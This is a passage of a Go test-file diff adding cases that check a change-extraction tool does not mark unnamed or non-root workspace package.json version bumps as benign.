+	t.Run("unnamed package.json version bump is not benign", func(t *testing.T) {
+		t.Parallel()
+
+		repo := t.TempDir()
+		runGit(t, repo, "init")
+		runGit(t, repo, "config", "user.email", "limier@example.test")
+		runGit(t, repo, "config", "user.name", "Limier Test")
+
+		writeFile(t, filepath.Join(repo, "packages", "is-number", "package.json"), `{"version":"6.0.0"}`+"\n")
+		writeFile(t, filepath.Join(repo, "packages", "a", "package.json"), `{"name":"@app/a","version":"1.0.0","dependencies":{"is-number":"^6.0.0"}}`+"\n")
+		runGit(t, repo, "add", ".")
+		runGit(t, repo, "commit", "-m", "base")
+		baseSHA := strings.TrimSpace(runGit(t, repo, "rev-parse", "HEAD"))
+
+		writeFile(t, filepath.Join(repo, "packages", "is-number", "package.json"), `{"version":"9.0.0"}`+"\n")
+		runGit(t, repo, "add", ".")
+		runGit(t, repo, "commit", "-m", "bump unnamed package version")
+		headSHA := strings.TrimSpace(runGit(t, repo, "rev-parse", "HEAD"))
+
+		res, err := extractGit(t.Context(), repo, baseSHA, headSHA)
+		if err != nil {
+			t.Fatalf("extractGit(unnamed package) error = %v", err)
+		}
+		if len(res.BenignFiles) != 0 {
+			t.Fatalf("BenignFiles = %#v, want none for unnamed package.json version bump", res.BenignFiles)
+		}
+
+		// Also verify direct ExtractChangesWithOptions fails closed for unnamed package.json.
+		resDirect := extractChanges([]FileChange{{
+			Path:        "packages/is-number/package.json",
+			Status:      "M",
+			BaseContent: []byte(`{"version":"6.0.0"}`),
+			HeadContent: []byte(`{"version":"9.0.0"}`),
+		}})
+		if len(resDirect.BenignFiles) != 0 {
+			t.Fatalf("resDirect.BenignFiles = %#v, want none for unnamed package.json", resDirect.BenignFiles)
+		}
+	})
+
+	t.Run("non-root workspace version bump with no direct dependent still fails closed when repo uses workspaces", func(t *testing.T) {
+		t.Parallel()
+
+		repo := t.TempDir()
+		runGit(t, repo, "init")
+		runGit(t, repo, "config", "user.email", "limier@example.test")
+		runGit(t, repo, "config", "user.name", "Limier Test")
+
+		writeFile(t, filepath.Join(repo, "package.json"), `{"name":"root","workspaces":["packages/*"]}`+"\n")
+		writeFile(t, filepath.Join(repo, "packages", "a", "package.json"), `{"name":"@app/a","version":"1.0.0","dependencies":{"is-odd":"^3.0.0"}}`+"\n")
+		writeFile(t, filepath.Join(repo, "packages", "is-number", "package.json"), `{"name":"is-number","version":"6.0.0"}`+"\n")
+		runGit(t, repo, "add", ".")
+		runGit(t, repo, "commit", "-m", "base")
+		baseSHA := strings.TrimSpace(runGit(t, repo, "rev-parse", "HEAD"))
+
+		writeFile(t, filepath.Join(repo, "packages", "is-number", "package.json"), `{"name":"is-number","version":"9.0.0"}`+"\n")
+		runGit(t, repo, "add", ".")
+		runGit(t, repo, "commit", "-m", "bump transitive workspace version")
+		headSHA := strings.TrimSpace(runGit(t, repo, "rev-parse", "HEAD"))
+
+		res, err := extractGit(t.Context(), repo, baseSHA, headSHA)
+		if err != nil {
+			t.Fatalf("extractGit(transitive workspace bump) error = %v", err)
+		}
+		if len(res.BenignFiles) != 0 {
+			t.Fatalf("BenignFiles = %#v, want none for non-root workspace version bump", res.BenignFiles)
+		}
+	})
+}
+
 func assertUpgrade(t *testing.T, got Upgrade, ecosystem string, pkg string, current string, candidate string) {
 	t.Helper()
 	if got.Ecosystem != ecosystem || got.Package != pkg || got.CurrentVersion != current || got.CandidateVersion != candidate {
